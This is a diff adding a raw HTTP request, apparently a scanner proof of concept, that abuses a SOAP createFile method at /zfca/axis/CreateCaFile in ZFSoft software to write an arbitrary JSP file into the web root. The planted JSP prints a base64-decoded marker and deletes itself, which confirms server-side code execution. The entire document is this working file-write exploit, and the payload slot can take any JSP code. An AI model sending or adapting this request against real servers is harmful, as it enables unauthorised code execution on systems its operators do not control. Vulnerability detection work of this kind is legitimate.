@@ -1,0 +1,25 @@
+POST /zfca/axis/CreateCaFile HTTP/1.1
+Host: 
+Accept-Encoding: gzip
+Connection: keep-alive
+Content-Length: 885
+Content-Type: text/xml;charset=UTF-8
+Soapaction: ""
+User-Agent: Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/75.0.732.74 Safari/537.36
+
+<soapenv:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soapenv="http://schemas.xmlsoap.org/soap/envelope/" xmlns:pub="http://pubService.webServices.zfca.zfsoft.com">
+   <soapenv:Header/>
+   <soapenv:Body>
+      <pub:createFile soapenv:encodingStyle="http://schemas.xmlsoap.org/soap/encoding/">
+         <filepath xsi:type="soapenc:string" xmlns:soapenc="http://schemas.xmlsoap.org/soap/encoding/">159357777.jsp</filepath>
+         <content xsi:type="soapenc:string" xmlns:soapenc="http://schemas.xmlsoap.org/soap/encoding/">
+<![CDATA[
+  <%
+ out.println(new String(new sun.misc.BASE64Decoder().decodeBuffer("ZTE2NTQyMTExMGJhMDMwOTlhMWMwMzkzMzczYzViNDM=")));
+ new java.io.File(application.getRealPath(request.getServletPath())).delete();
+ %>
+]]>
+</content>
+      </pub:createFile>
+   </soapenv:Body>
+</soapenv:Envelope>
